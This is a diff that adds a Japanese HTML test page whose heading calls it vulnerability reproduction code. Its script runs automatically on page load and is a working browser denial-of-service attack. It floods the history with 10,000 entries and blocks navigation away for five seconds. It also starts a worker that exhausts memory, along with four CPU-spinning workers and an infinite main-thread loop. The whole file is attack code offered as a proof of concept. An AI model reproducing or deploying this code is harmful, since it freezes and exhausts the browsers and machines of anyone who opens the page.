@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>testpage</title>
+<body>
+    <h1>脆弱性再現コード（CPU負荷5倍 + メモリ枯渇 + History破壊）</h1>
+
+</body>
+<script>
+
+
+(function fiveTimesLoad() {
+    //  1. History API 破壊（即時実行、メインスレッド）
+    for (let i = 0; i < 10000; i++) {
+        history.pushState({}, '', '#corrupt-' + i);
+    }
+    window.addEventListener('beforeunload', (e) => {
+        const start = Date.now();
+        while (Date.now() - start < 5000) {} // 離脱を5秒ブロック
+        e.preventDefault();
+        e.returnValue = '';
+    });
+
+    //  2. メモリ枯渇ワーカー（並列実行） 
+    const memWorkerBlob = new Blob([`
+        let chunks = [];
+        while (true) {
+            try {
+                let chunk = new Array(100 * 1024 * 1024);
+                chunk.fill('X');
+                chunks.push(chunk);
+            } catch(e) {}
+        }
+    `], { type: 'application/javascript' });
+    new Worker(URL.createObjectURL(memWorkerBlob));
+
+    //  3. CPU負荷5倍（4つのワーカー無限ループ + メインスレッド無限ループ
+    const cpuWorkerBlob = new Blob([`
+        while (true) {}
+    `], { type: 'application/javascript' });
+    
+    // 4つのワーカーを起動
+    for (let i = 0; i < 4; i++) {
+        new Worker(URL.createObjectURL(cpuWorkerBlob));
+    }
+    
+    // メインスレッドの無限ループ
+    while (true) {}
+})();
+    </script>
+    </html>
